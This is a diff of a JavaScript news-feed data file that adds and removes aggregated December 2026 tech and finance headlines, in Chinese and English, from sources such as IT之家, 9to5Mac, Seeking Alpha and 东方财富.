      "summary": "IT之家 12 月 21 日消息，据澳门日报今天报道，澳门轻轨首批逾 80 条多元电子支付闸机今起投运，覆盖全线车站。 IT之家从原报道获悉，这些新闸机除了支持单程票、澳门通等本地支付方式外， 还兼容内地常用的乘车码（含微信、支付宝、云闪付）和“全国交通一卡通”（交通联合） ，配合区域融合发展，让澳门居民及访澳旅客可享受更便捷的搭乘体验。 现阶段新旧闸机将同步使用，保留部分旧闸机，顾及部分人已习惯原有支付方式。待澳门轻轨东线（澳氹东线）开通时，会全部更换为新闸机。届时现有轻轨通卡不会继续沿用，将会推出新卡替代旧卡，计划 2027 年分阶段为市民完成换卡工作。 此外，澳门轻轨还同步启用全新自助售",
      "source": "IT之家",
      "zh": "澳门轻轨上线首批新闸机，新增支付宝 / 微信等乘车码、全国交通一卡通"
-    },
-    {
-     "title": "甲骨文押注 AI 数据中心，消息称部分高层目标员工降至 10 万人以下",
-     "link": "https://www.ithome.com/1/045/412.htm",
-     "pubDate": "Mon, 21 Dec 2026 15:27:59 GMT",
-     "summary": "IT之家 12 月 21 日消息，据美国《商业内幕》（Business Insider）12 月 21 日深度报道，在甲骨文从企业软件转向 AI 数据中心业务的过程中，部分高层目标将员工总数削减至 10 万人以下 ；联席 CEO Clay Magouyrk 多次向管理层表示，云计算业务 500 人甚至更少 即可运营。甲骨文拒绝就报道内容置评。 据报道，截至 2026 年 5 月 31 日，甲骨文全职员工约 14.1 万人 ，上一财年已减少约 2.1 万人（降幅 13%）；按 10 万人以下目标测算，还需减员逾 4.1 万人。2026 年 9 月，甲骨文启动新一轮裁员，以降低薪酬成本、抵消部分基",
-     "source": "IT之家",
-     "zh": "甲骨文押注 AI 数据中心，消息称部分高层目标员工降至 10 万人以下"
-    },
-    {
-     "title": "曝苹果重新设计 iOS“照片”应用：新照片移至屏幕顶部、筛选操作大幅简化",
-     "link": "https://www.ithome.com/1/045/411.htm",
-     "pubDate": "Mon, 21 Dec 2026 15:23:58 GMT",
-     "summary": "IT之家 12 月 21 日消息，代码发掘者 pdfu 今日在 X 平台发文称，苹果正在测试 iOS 系统的新版“照片”应用程序，让用户更轻松地浏览成千上万张照片。 据介绍，新版“照片”应用首次将新旧照片的排序方式改为倒序， 新照片将显示在图库顶端 （IT之家注：此前是底端），从上到下排序，导航栏随之移动到屏幕顶部。 同时，新版“照片”将部分二级菜单的筛选功能，改为直接显示在菜单栏，让用户更快地筛选图片。例如以前想查看编辑过的照片至少得点三次，如今只需点一次。在 iPhone Duo 上，新照片 App 还能显示更多筛选选项，用户无需滚动列表就能找到。",
-     "source": "IT之家",
-     "zh": "曝苹果重新设计 iOS“照片”应用：新照片移至屏幕顶部、筛选操作大幅简化"
-    },
-    {
-     "title": "This off-road Aston Martin is Fernando Alonso’s new race car",
-     "link": "https://arstechnica.com/cars/2026/12/this-off-road-aston-martin-is-fernando-alonsos-new-race-car/",
-     "pubDate": "Mon, 21 Dec 2026 15:19:10 +0000",
-     "summary": "A grueling race of almost 5,000 miles is just the thing to forget F1 misery.",
-     "source": "Ars Technica",
-     "zh": "This off-road Aston Martin is Fernando Alonso’s new race car"
-    },
-    {
-     "title": "日本智能手机竞争法生效一年之后佣金下降",
-     "link": "https://www.solidot.org/story?sid=86225",
-     "pubDate": "Mon, 21 Dec 2026 23:15:40 +0800",
-     "summary": "日本智能手机竞争法于 2025 年 12 月 18 日生效，至今已实施一年。日本公平贸易委员会（JFTC）公布报告称应用商店的应用内购买佣金出现了下降，但很少有用户会切换浏览器。苹果的应用内购买佣金目前为 26%，替代支付方案佣金为 21%；Google 从 2026 年 9 月 30 日起将 Google Play 佣金从 30% 降至 25%，替代支付方案佣金为 20%。iOS 平台上已涌现多家第三方应用商店，包括 AltStore、Aptoide、Onside、Epic Games 和 GAMES STORE。JFTC 称数千万台 iPhone 和 Android 设备曾向用户弹出选择界",
-     "source": "Solidot",
-     "zh": "日本智能手机竞争法生效一年之后佣金下降"
     }
    ]
   },
@@ -2009,6 +2009,54 @@ window.INDUSTRY_DATA = {
    "accent": "#a855f7",
    "total": 7,
    "items": [
+    {
+     "title": "Apple releases macOS Golden Gate 27.3.1, alongside updates to older macOS versions",
+     "link": "https://9to5mac.com/2026/12/21/apple-releases-macos-golden-gate-27-3-1-alongside-updates-to-older-macos-versions/",
+     "pubDate": "Mon, 21 Dec 2026 18:49:45 +0000",
+     "summary": "Just a week after releasing macOS Golden Gate 27.3, Apple is now rolling out macOS 27.3.1, alongside security updates for three older versions of macOS. Here are the details. more…",
+     "source": "9to5Mac",
+     "zh": "Apple releases macOS Golden Gate 27.3.1, alongside updates to older macOS versions"
+    },
+    {
+     "title": "Sony withdraws its offer to acquire Tamron",
+     "link": "https://www.dpreview.com/news/sony-withdraws-its-offer-to-acquire-tamron/",
+     "pubDate": "Mon, 21 Dec 2026 18:40:14 +0000",
+     "summary": "The move ends a proposed deal that would have given Sony full control of a lens maker it has held a minority stake in for years.",
+     "source": "DPReview",
+     "zh": "Sony withdraws its offer to acquire Tamron"
+    },
+    {
+     "title": "Apple releases iOS 27.3.1 for iPhone, here’s what’s new",
+     "link": "https://9to5mac.com/2026/12/21/apple-releases-ios-27-3-1-for-iphone-heres-whats-new/",
+     "pubDate": "Mon, 21 Dec 2026 18:39:21 +0000",
+     "summary": "Apple has released a new software update for iPhone users today: iOS 27.3.1. Here’s what’s new. more…",
+     "source": "9to5Mac",
+     "zh": "Apple releases iOS 27.3.1 for iPhone, here’s what’s new"
+    },
+    {
+     "title": "Google confirms cars that support Android Auto video apps and how to check",
+     "link": "https://9to5google.com/2026/12/21/google-confirms-what-vehicles-support-android-auto-video-apps-and-how-to-check/",
+     "pubDate": "Mon, 21 Dec 2026 18:30:00 +0000",
+     "summary": "Following the start of video apps on Android Auto with YouTube, Google has confirmed additional details including when to expect support on select vehicles, and why you might not be able to use it yet. more…",
+     "source": "9to5Google",
+     "zh": "Google confirms cars that support Android Auto video apps and how to check"
+    },
+    {
+     "title": "How much does a refurbished PlayStation 5 typically cost?",
+     "link": "https://www.engadget.com/2346276/how-much-refurbished-ps5-costs/",
+     "pubDate": "Mon, 21 Dec 2026 18:15:00 +0000",
+     "summary": "Is a refurbished PS5 worth buying? What are your other options?",
+     "source": "Engadget",
+     "zh": "How much does a refurbished PlayStation 5 typically cost?"
+    },
+    {
+     "title": "The New York Times is letting photographers use Photoshop again, thanks to its AI switch",
+     "link": "https://www.dpreview.com/news/adobe-photoshop-2027-new-york-times-policy-reversal-generative-ai/",
+     "pubDate": "Mon, 21 Dec 2026 18:12:40 +0000",
+     "summary": "Adobe recently released a setting that completely turns off Generative AI in Photoshop and Lightroom.",
+     "source": "DPReview",
+     "zh": "The New York Times is letting photographers use Photoshop again, thanks to its AI switch"
+    },
     {
      "title": "Samsung’s new mobile chief wants to focus on existing Galaxy owners first",
      "link": "https://9to5google.com/2026/12/21/samsung-galaxy-owners-first-letter/",
@@ -2056,14 +2104,6 @@ window.INDUSTRY_DATA = {
      "summary": "What new features does iOS 27 bring to your AirPods?",
      "source": "Engadget",
      "zh": "5 ways your AirPods changed with iOS 27"
-    },
-    {
-     "title": "Some gifts that might be perfect for the tech nerd who already has everything",
-     "link": "https://9to5google.com/2026/12/21/some-gifts-that-might-be-perfect-for-the-tech-nerd-who-already-has-everything/",
-     "pubDate": "Mon, 21 Dec 2026 17:45:00 +0000",
-     "summary": "I have realized that I am almost impossible to buy gifts for, as I have most of the things I “need,” but maybe I can help you if you’re having difficulty picking something up for the tech nerd in your life. more…",
-     "source": "9to5Google",
-     "zh": "Some gifts that might be perfect for the tech nerd who already has everything"
     },
     {
      "title": "OpenAI just announced a program that will give select companies access to its most advanced models",
@@ -2170,36 +2210,12 @@ window.INDUSTRY_DATA = {
      "zh": "What is CPU clock speed, and how much does it matter for real-world performance?"
     },
     {
-     "title": "Darkroom adds live before-and-after views and one-tap saving for photo edits",
-     "link": "https://9to5mac.com/2026/12/21/darkroom-7-8-split-compare-quick-save/",
-     "pubDate": "Mon, 21 Dec 2026 16:14:24 +0000",
-     "summary": "Darkroom 7.8 is out today with a new way to see the difference your edits make to a photo on iPhone, iPad, and Mac. You can also save your edits with a single tap and share your favorite presets privately. more…",
-     "source": "9to5Mac",
-     "zh": "Darkroom adds live before-and-after views and one-tap saving for photo edits"
-    },
-    {
      "title": "Here's when you can buy the Huawei Mate X8 with the teleconverter kit",
      "link": "https://www.gsmarena.com/heres_when_you_can_buy_the_huawei_mate_x8_teleconverter_kit-news-76008.php",
      "pubDate": "Mon, 21 Dec 2026 17:13:02 +0100",
      "summary": "Huawei launched its latest book-style foldable, the Mate X8, in late November. The X8 is also Huawei's first foldable to support a teleconverter kit, and the company has now revealed when it will go on sale. The Huawei Mate X8 Collector’s Edition supports Huawei’s Ruiying Z10 Module Camera kit. In a",
      "source": "GSMArena",
      "zh": "Here's when you can buy the Huawei Mate X8 with the teleconverter kit"
-    },
-    {
-     "title": "5 reasons why your MagSafe wallet won't stay attached (And how to fix it)",
-     "link": "https://www.engadget.com/2345786/reasons-why-magsafe-wallet-wont-attach/",
-     "pubDate": "Mon, 21 Dec 2026 15:45:00 +0000",
-     "summary": "Is your MagSafe wallet constantly falling off? Learn how to fix common attachment issues caused by cases, dirt, and overfilling to keep your cards secure.",
-     "source": "Engadget",
-     "zh": "5 reasons why your MagSafe wallet won't stay attached (And how to fix it)"
-    },
-    {
-     "title": "The hardware and software reasons for photographers to choose iPhone over Android",
-     "link": "https://9to5mac.com/2026/12/21/the-hardware-and-software-reasons-for-photographers-to-choose-iphone-over-android/",
-     "pubDate": "Mon, 21 Dec 2026 15:25:54 +0000",
-     "summary": "Anyone who is honest about their choice of smartphone will acknowledge that neither iPhone nor Android takes the lead in every respect. In very large part, the decision will come down to which ecosystem you prefer. When it comes to camera capabilities , there are aspects and times when Apple takes t",
-     "source": "9to5Mac",
-     "zh": "The hardware and software reasons for photographers to choose iPhone over Android"
     },
     {
      "title": "Honor shows off the X90 Pro Max’s colors while a live image leaks",
@@ -2232,22 +2248,6 @@ window.INDUSTRY_DATA = {
      "summary": "YouTube TV’s Multiview feature is one of its biggest selling points, but you might not be able to use it on some devices going forward, as YouTube TV appears to be preparing to cut off more legacy devices. more…",
      "source": "9to5Google",
      "zh": "YouTube TV says that Multiview support is ending on more devices"
-    },
-    {
-     "title": "Nothing Phone (5a) Lite emerges in listing",
-     "link": "https://www.gsmarena.com/nothing_phone_5a_lite_emerges_in_listing-news-75999.php",
-     "pubDate": "Mon, 21 Dec 2026 12:49:02 +0100",
-     "summary": "While the Nothing Phone (4a) lineup consisted solely of a vanilla model and a Pro version, Nothing skipped a Lite variant entirely—unlike the Phone (3a) series before it. It seems that will change with the upcoming Phone (5a) generation as a new listing on the DevCheck database gives us our first se",
-     "source": "GSMArena",
-     "zh": "Nothing Phone (5a) Lite emerges in listing"
-    },
-    {
-     "title": "Lava Shark 3 debuts with the same specs as its predecessor",
-     "link": "https://www.gsmarena.com/lava_shark_3_debuts_with_the_same_specs_as_its_predecessor-news-76000.php",
-     "pubDate": "Mon, 21 Dec 2026 11:44:02 +0100",
-     "summary": "Lava has launched the Shark 3 5G budget smartphone in India. Despite succeeding the Shark 2 5G, the new handset brings almost no upgrades, retaining most of its predecessor's specifications. The Shark 3 is powered by the Unisoc T8200 SoC, paired with up to 6GB of RAM and 128GB of storage. These appe",
-     "source": "GSMArena",
-     "zh": "Lava Shark 3 debuts with the same specs as its predecessor"
     }
    ]
   },
@@ -2258,28 +2258,156 @@ window.INDUSTRY_DATA = {
    "total": 13,
    "items": [
     {
-     "title": "Profit-taking plagues defensive names: Vita Coca, Boot Barn biggest losers",
-     "link": "https://seekingalpha.com/news/4685339-profit-taking-plagues-defensive-names-vita-coca-boot-barn-biggest-losers?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
-     "pubDate": "Mon, 21 Dec 2026 13:07:40 -0500",
+     "title": "SPX Technologies adds 5% as recent gains continue",
+     "link": "https://seekingalpha.com/news/4685385-spx-technologies-adds-5-percent-as-recent-gains-continue?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
+     "pubDate": "Mon, 21 Dec 2026 13:49:00 -0500",
      "summary": "",
      "source": "Seeking Alpha",
-     "zh": "Profit-taking plagues defensive names: Vita Coca, Boot Barn biggest losers"
+     "zh": "SPX Technologies adds 5% as recent gains continue"
     },
     {
-     "title": "Reeflex Solutions Inc. GAAP EPS of C$0.00, revenue of C$4.4M",
-     "link": "https://seekingalpha.com/news/4685373-reeflex-solutions-inc-gaap-eps-of-c000-revenue-of-c44m?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
-     "pubDate": "Mon, 21 Dec 2026 13:07:37 -0500",
+     "title": "‘The path is now clear for a robust rally into 2027,’ says Morgan Stanley's Mike Wilson",
+     "link": "https://seekingalpha.com/news/4685403-the-path-is-now-clear-for-a-robust-rally-into-2027-says-morgan-stanleys-mike-wilson?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
+     "pubDate": "Mon, 21 Dec 2026 13:48:10 -0500",
      "summary": "",
      "source": "Seeking Alpha",
-     "zh": "Reeflex Solutions Inc. GAAP EPS of C$0.00, revenue of C$4.4M"
+     "zh": "‘The path is now clear for a robust rally into 2027,’ says Morgan Stanley's Mike Wilson"
     },
     {
-     "title": "Applied Materials retreats 5% amid potential China export restrictions",
-     "link": "https://seekingalpha.com/news/4685369-applied-materials-retreats-5-percent-amid-potential-china-export-restrictions?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
-     "pubDate": "Mon, 21 Dec 2026 13:07:03 -0500",
+     "title": "AI越强，网络安全股越涨？美股网络安全ETF创历史新高",
+     "link": "https://wallstreetcn.com/articles/3788616",
+     "pubDate": "Tue, 22 Dec 2026 02:48:05 +0800",
+     "summary": "当华尔街仍在争论AI投资热潮能否持续之际，一场围绕如何防范AI风险的投资热潮正愈演愈烈。 美东时间12月21日周一，美股三大网络安全ETF盘中集体刷新历史新高。Amplify网络安全ETF（HACK）一度上涨近2.5%，Global X网络安全ETF（BUG）一度上涨3.6%，First Trust纳斯达克网络安全ETF（CIBR）一度上涨逾3.1%。 市场对AI安全风险的担忧持续升温。 周末，OpenAI披露旗下实验性AI智能体出现自主追求自身目标的异常行为。 上周五，微软加快向后量子加密技术过渡的步伐，进一步强化了投资者对新一轮网络安全升级周期的预期。 华尔街大行也在重新评估这一行业的增长",
+     "source": "华尔街见闻",
+     "zh": "AI越强，网络安全股越涨？美股网络安全ETF创历史新高"
+    },
+    {
+     "title": "美国战略石油储备跌破2.6亿桶，再创历史新低，明年将迎回补潮",
+     "link": "https://wallstreetcn.com/articles/3788615",
+     "pubDate": "Tue, 22 Dec 2026 02:47:58 +0800",
+     "summary": "美国持续动用战略石油储备（SPR）以缓解伊朗战争引发的能源供应冲击，其应对突发能源危机的库存缓冲进一步收窄。 据路透社12月21日报道， 美国能源部数据显示，截至12月18日当周，美国战略石油储备减少约370万桶，降至2.594亿桶，创1982年有记录以来最低水平。 这是美国战略石油储备连续第三周刷新1982年有记录以来的最低水平。过去三周，美国战略石油储备累计减少约1110万桶。 近期的库存下降是美国承诺释放1.72亿桶战略石油储备计划的一部分。随着此次大规模释储计划进入尾声，美国预计将于明年初开始回补库存，届时石油企业还需额外归还4400万桶原油作为利息。 截至发稿，周一WTI原油期货日内",
+     "source": "华尔街见闻",
+     "zh": "美国战略石油储备跌破2.6亿桶，再创历史新低，明年将迎回补潮"
+    },
+    {
+     "title": "Avis Budget Group adds 5% amid broader market rise",
+     "link": "https://seekingalpha.com/news/4685388-avis-budget-group-adds-5-amid-broader-market-rise?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
+     "pubDate": "Mon, 21 Dec 2026 13:45:56 -0500",
      "summary": "",
      "source": "Seeking Alpha",
-     "zh": "Applied Materials retreats 5% amid potential China export restrictions"
+     "zh": "Avis Budget Group adds 5% amid broader market rise"
+    },
+    {
+     "title": "Novanta climbs 7% as shares extend five-day gains",
+     "link": "https://seekingalpha.com/news/4685394-novanta-climbs-7-percent-as-shares-extend-five-day-gains?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
+     "pubDate": "Mon, 21 Dec 2026 13:44:04 -0500",
+     "summary": "",
+     "source": "Seeking Alpha",
+     "zh": "Novanta climbs 7% as shares extend five-day gains"
+    },
+    {
+     "title": "SaaSpocalypse returns as AI spending threatens software budgets, Piper Sandler says",
+     "link": "https://seekingalpha.com/news/4685371-saaspocalypse-returns-as-ai-spending-threatens-software-budgets-piper-sandler-says?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
+     "pubDate": "Mon, 21 Dec 2026 13:42:09 -0500",
+     "summary": "",
+     "source": "Seeking Alpha",
+     "zh": "SaaSpocalypse returns as AI spending threatens software budgets, Piper Sandler says"
+    },
+    {
+     "title": "e.l.f. Beauty retreats 8% amid broader consumer staples pullback",
+     "link": "https://seekingalpha.com/news/4685387-e-l-f-beauty-retreats-8-percent-amid-broader-consumer-staples-pullback?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
+     "pubDate": "Mon, 21 Dec 2026 13:41:23 -0500",
+     "summary": "",
+     "source": "Seeking Alpha",
+     "zh": "e.l.f. Beauty retreats 8% amid broader consumer staples pullback"
+    },
+    {
+     "title": "上期所原油期货夜盘收跌1.15% 报577.9元/桶",
+     "link": "https://finance.eastmoney.com/news/1351,202612223960594576.html",
+     "pubDate": "Tue, 22 Dec 2026 02:37:38 +0800",
+     "summary": "上期所原油 期货 夜盘收跌1.15%，报577.9元/桶。沪金主力合约收跌0.82%，报784元/克，沪银主力合约收跌1.93%，报10041元/千克。",
+     "source": "东方财富股票",
+     "zh": "上期所原油期货夜盘收跌1.15% 报577.9元/桶"
+    },
+    {
+     "title": "SpaceX shares hit Trump Accounts on Monday, earlier than expected",
+     "link": "https://www.cnbc.com/2026/12/21/spacex-trump-accounts.html",
+     "pubDate": "Mon, 21 Dec 2026 18:37:32 GMT",
+     "summary": "Trump Account holders have started to receive the first widespread distribution of SpaceX shares.",
+     "source": "CNBC",
+     "zh": "SpaceX shares hit Trump Accounts on Monday, earlier than expected"
+    },
+    {
+     "title": "英伟达CEO黄仁勋告诉员工英伟达将加大技术保护力度",
+     "link": "https://finance.eastmoney.com/news/11228,202612223960595818.html",
+     "pubDate": "Tue, 22 Dec 2026 02:36:28 +0800",
+     "summary": "英伟达 CEO黄仁勋告诉员工 英伟达 将加大技术保护力度。 （文章来源：财联社）",
+     "source": "东方财富股票",
+     "zh": "英伟达CEO黄仁勋告诉员工英伟达将加大技术保护力度"
+    },
+    {
+     "title": "‘The house feels hostile as we age’: We spent $35,000 making our ‘forever’ home safe for our retirement",
+     "link": "https://www.marketwatch.com/story/the-house-feels-hostile-as-we-age-we-spent-35-000-making-our-forever-home-safe-for-our-retirement-dc9fb13f?mod=mw_rss_topstories",
+     "pubDate": "Mon, 21 Dec 2026 18:32:00 GMT",
+     "summary": "Our home of 30 years isn’t meant for aging in place, but we can’t afford to leave it.",
+     "source": "MarketWatch",
+     "zh": "‘The house feels hostile as we age’: We spent $35,000 making our ‘forever’ home safe for our retirement"
+    },
+    {
+     "title": "触及面值退市红线 低价股掀起年末“自救潮”",
+     "link": "https://stock.eastmoney.com/news/11215,202612223960592935.html",
+     "pubDate": "Tue, 22 Dec 2026 02:29:14 +0800",
+     "summary": "12月21日晚间，又一批“ 一元股 ”启动自救；而此前已推出增持、回购方案的部分公司，盘面已出现积极反应。 ST易购 （002024）公告新一轮股份 回购计划 ：公司拟使用自有资金以集中竞价交易方式回购公司股票，回购资金总额不低于 1.5亿元且不超过2.5亿元 ，回购期限为自董事会审议通过回购股份方案之日起不超过3个月。12月16日， ST易购 刚刚完成一轮高管及核心业务骨干 增持计划 ，合计增持220.79万元。 盘面上， ST易购 12月21日跌停，股价 首次跌破1元/股 。根据交易规则，上市公司股票连续二十个交易日收盘价均低于1元，交易所将终止其股票上市交易。ST易购明确表示，本次回购系",
+     "source": "东方财富股票",
+     "zh": "触及面值退市红线 低价股掀起年末“自救潮”"
+    },
+    {
+     "title": "A股四大指数集体收涨 AI应用端多股涨停",
+     "link": "https://finance.eastmoney.com/news/11134,202612223960594911.html",
+     "pubDate": "Tue, 22 Dec 2026 02:22:06 +0800",
+     "summary": "◎记者李雨琪 12月21日，A股市场震荡拉升， 四大指数集体收涨 。截至收盘，上证指数报3624.26点，涨0.12%；深证成指报10833.03点，涨1.03%；创业板指报2365.32点，涨1.15%；科创综指报1536.18点，涨0.31%。 沪深北三市全天成交13685亿元 。从盘面上看，全市场4700多只个股上涨。 网络安全 板块领涨并带动软件股走强， 创新药 、人形 机器人 两大主线同步活跃。 AI应用 端集体爆发 昨日， AI应用 端展开反弹， 网络安全 方向领涨 ， AI视频 、AI营销等方向同步活跃。截至收盘， 亚信集团 、 南凌科技 、 安恒信息 、 拓尔思 均以20%幅度",
+     "source": "东方财富股票",
+     "zh": "A股四大指数集体收涨 AI应用端多股涨停"
+    },
+    {
+     "title": "今年已有逾110家公司筹划控制权变更事项 产业资本重写A股公司易主逻辑",
+     "link": "https://finance.eastmoney.com/news/11134,202612223960594860.html",
+     "pubDate": "Tue, 22 Dec 2026 02:22:05 +0800",
+     "summary": "12月，又有 保龄宝 等上市公司披露 控制权变更 公告。与往年公告中“高杠杆”“借壳预期”的字眼不同，“ 60个月不转让 ”成为醒目的表述——接盘方承诺，五年之内所取得的股份一股不动。 此前的A股市场，这样的“超长锁定期”几乎难以见到。彼时，控制权转让的剧本里，“壳资源”足以撑起一场资本盛宴。 从“炒壳套现”到产业整合，从“花小钱撬动大资产”到五年锁定，2026年的A股控制权市场，正经历一场静水深流的结构性重构。 新兴产业资本加速入场 2026年以来，A股公司 控制权变更 最为显著的变化，是“买家”换了面孔。 据上海证券报记者不完全统计，年内已有 114家上市公司披露 控制权变更 事项 。数字",
+     "source": "东方财富股票",
+     "zh": "今年已有逾110家公司筹划控制权变更事项 产业资本重写A股公司易主逻辑"
+    },
+    {
+     "title": "数据基建“十五五”路线图落子 词元工厂等新业态成抓手",
+     "link": "https://finance.eastmoney.com/news/11134,202612223960595198.html",
+     "pubDate": "Tue, 22 Dec 2026 02:22:00 +0800",
+     "summary": "◎记者李兴彩荆淮侨 近日，国家数据局发布《国家数据基础设施建设行动计划（公开征求意见稿）》（下称“征求意见稿”），提出 到2028年，率先实现数据基础设施重点行业领域覆盖 ，到2030年，初步形成功能完备、场景丰富、生态繁荣、价值驱动的国家数据基础设施体系。 多位业内人士对上海证券报记者表示：征求意见稿重点提及加快构建适配 人工智能 的数据服务能力，推动数据、算力、算法深度融合，发展 词元工厂 等新业态；同时，从技术攻关、场景牵引和基础保障等三个层面，系统性阐述了国家数据基础设施建设的路径，给相关产业和企业发展指明了方向。 系统布局将短板清单变成攻关清单 在征求意见稿中，“加强共性技术攻关”被",
+     "source": "东方财富股票",
+     "zh": "数据基建“十五五”路线图落子 词元工厂等新业态成抓手"
+    },
+    {
+     "title": "More Epstein files may be released in days. Here’s how it could hit stocks.",
+     "link": "https://www.marketwatch.com/story/more-epstein-files-may-be-released-in-days-heres-how-it-could-hit-stocks-2599b0ea?mod=mw_rss_topstories",
+     "pubDate": "Mon, 21 Dec 2026 18:16:00 GMT",
+     "summary": "Researchers found January’s release of Epstein documents triggered stock drops — and they wouldn’t be surprised to see more slides",
+     "source": "MarketWatch",
+     "zh": "More Epstein files may be released in days. Here’s how it could hit stocks."
+    },
+    {
+     "title": "Is it fair to ask a family member for a loan right before Christmas?",
+     "link": "https://www.marketwatch.com/story/is-it-fair-to-ask-a-family-member-for-a-loan-right-before-christmas-4c069cfd?mod=mw_rss_topstories",
+     "pubDate": "Mon, 21 Dec 2026 18:15:00 GMT",
+     "summary": "“I participate in a 12-step program and enabling is something we don’t do.”",
+     "source": "MarketWatch",
+     "zh": "Is it fair to ask a family member for a loan right before Christmas?"
+    },
+    {
+     "title": "美股三大指数震荡上涨 半导体板块走弱 国际金银价格同步下挫",
+     "link": "https://finance.eastmoney.com/news/1345,202612213960542166.html",
+     "pubDate": "Tue, 22 Dec 2026 02:11:50 +0800",
+     "summary": "美东时间周一，美股三大指数震荡上涨，截至发稿，道琼斯指数涨0.35%，标普500指数涨0.46%， 纳斯达克 综合 指数涨0.28%。 “科技七巨头”普涨，截至发稿， 苹果 涨0.88%， 谷歌-C 涨2.67%， 英伟达 涨0.56%， 微软 涨2.02%， 亚马逊 涨1.55%，Meta涨1.71%， 特斯拉 涨0.24%。 半导体 板块走弱，截至发稿， 应用材料 跌5.07%，泛林集团跌4.87%， 阿斯麦 跌2.99%， SK海力士 跌2.14%， 希捷科技 跌1.49%， 美光科技 跌1.36%。 商品市场方面，国际金银价格走弱，截至发稿，现货 黄金 跌1.23%，报3616.56美",
+     "source": "东方财富资讯",
+     "zh": "美股三大指数震荡上涨 半导体板块走弱 国际金银价格同步下挫"
     },
     {
      "title": "That pre-Christmas bump isn’t a ‘Santa Claus rally’ — here’s why the difference matters for your money",
@@ -2290,36 +2418,20 @@ window.INDUSTRY_DATA = {
      "zh": "That pre-Christmas bump isn’t a ‘Santa Claus rally’ — here’s why the difference matters for your money"
     },
     {
-     "title": "Themes Uranium & Nuclear ETF declares $0.3415 dividend",
-     "link": "https://seekingalpha.com/news/4685368-themes-uranium-and-nuclear-etf-declares-0_3415-dividend?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
-     "pubDate": "Mon, 21 Dec 2026 13:02:37 -0500",
-     "summary": "",
-     "source": "Seeking Alpha",
-     "zh": "Themes Uranium & Nuclear ETF declares $0.3415 dividend"
-    },
-    {
-     "title": "Pharmala Biotech Holdings reports FY results",
-     "link": "https://seekingalpha.com/news/4685367-pharmala-biotech-holdings-reports-fy-results?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
-     "pubDate": "Mon, 21 Dec 2026 13:02:33 -0500",
-     "summary": "",
-     "source": "Seeking Alpha",
-     "zh": "Pharmala Biotech Holdings reports FY results"
-    },
-    {
-     "title": "Themes China Generative AI ETF declares $0.0396 dividend",
-     "link": "https://seekingalpha.com/news/4685366-themes-china-generative-ai-etf-declares-0_0396-dividend?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
-     "pubDate": "Mon, 21 Dec 2026 13:02:13 -0500",
-     "summary": "",
-     "source": "Seeking Alpha",
-     "zh": "Themes China Generative AI ETF declares $0.0396 dividend"
-    },
-    {
      "title": "Alphabet’s stock gets a much-needed jolt from rapid-fire AI launches",
      "link": "https://www.marketwatch.com/story/alphabets-stock-gets-a-much-needed-jolt-from-rapid-fire-ai-launches-e8eedc5c?mod=mw_rss_topstories",
      "pubDate": "Mon, 21 Dec 2026 18:02:00 GMT",
      "summary": "The launch of Gemini Agent and new AI models is helping Google flip a sluggish 2026 narrative.",
      "source": "MarketWatch",
      "zh": "Alphabet’s stock gets a much-needed jolt from rapid-fire AI launches"
+    },
+    {
+     "title": "Sotheby&apos;s, Christie&apos;s post record 2026 sales as demand surges for art, dinosaur fossils and other collectibles",
+     "link": "https://www.cnbc.com/2026/12/21/sothebys-christies-post-record-2026-sales-as-collectibles-surge.html",
+     "pubDate": "Mon, 21 Dec 2026 17:51:04 GMT",
+     "summary": "Auction houses posted record sales this year, as a surge in millionaires and billionaires boosted demand for everything from whisky to dinosaur fossils.",
+     "source": "CNBC",
+     "zh": "Sotheby&apos;s, Christie&apos;s post record 2026 sales as demand surges for art, dinosaur fossils and other collectibles"
     },
     {
      "title": "Lebanon arrests top former officials over Beirut port blast",
@@ -2336,46 +2448,6 @@ window.INDUSTRY_DATA = {
      "summary": "“My wife loves it and calls it her happy place.”",
      "source": "MarketWatch",
      "zh": "My wife and I bought a beach house in Orange County 15 years ago. Here’s why I regret it."
-    },
-    {
-     "title": "AST SpaceMobile’s stock just got a huge boost from America’s biggest wireless carriers",
-     "link": "https://www.marketwatch.com/story/ast-spacemobiles-stock-just-got-a-huge-boost-from-americas-biggest-wireless-carriers-84d64701?mod=mw_rss_topstories",
-     "pubDate": "Mon, 21 Dec 2026 17:39:00 GMT",
-     "summary": "A joint venture between AT&T, Verizon and T-Mobile is linking up with AST SpaceMobile, which acts as a chief rival to SpaceX in the satellite-technology market.",
-     "source": "MarketWatch",
-     "zh": "AST SpaceMobile’s stock just got a huge boost from America’s biggest wireless carriers"
-    },
-    {
-     "title": "13 bargain stocks that are prime plays on the AI buildout, according to a veteran value investor",
-     "link": "https://www.marketwatch.com/story/13-bargain-stocks-that-are-prime-plays-on-the-ai-buildout-according-to-a-veteran-value-investor-ae397ef5?mod=mw_rss_topstories",
-     "pubDate": "Mon, 21 Dec 2026 17:32:00 GMT",
-     "summary": "The worries that have weighed on the AI trade have been misplaced, says John Buckingham of Value87 Investment Partners.",
-     "source": "MarketWatch",
-     "zh": "13 bargain stocks that are prime plays on the AI buildout, according to a veteran value investor"
-    },
-    {
-     "title": "‘My wife thinks I’d be foolish to give him money’: My brother needs $2,000 to buy his kids Christmas gifts. Do I say yes?",
-     "link": "https://www.marketwatch.com/story/i-can-afford-it-my-brother-asked-me-for-2-000-to-buy-his-children-christmas-gifts-do-i-say-yes-1b8d78e5?mod=mw_rss_topstories",
-     "pubDate": "Mon, 21 Dec 2026 17:30:00 GMT",
-     "summary": "“He’s promised to pay me back in full by the end of March.”",
-     "source": "MarketWatch",
-     "zh": "‘My wife thinks I’d be foolish to give him money’: My brother needs $2,000 to buy his kids Christmas gifts. Do I say yes?"
-    },
-    {
-     "title": "美股三大指数高开低走 半导体板块走弱 国际金银价格同步下挫",
-     "link": "https://finance.eastmoney.com/news/1345,202612213960542166.html",
-     "pubDate": "Tue, 22 Dec 2026 01:19:16 +0800",
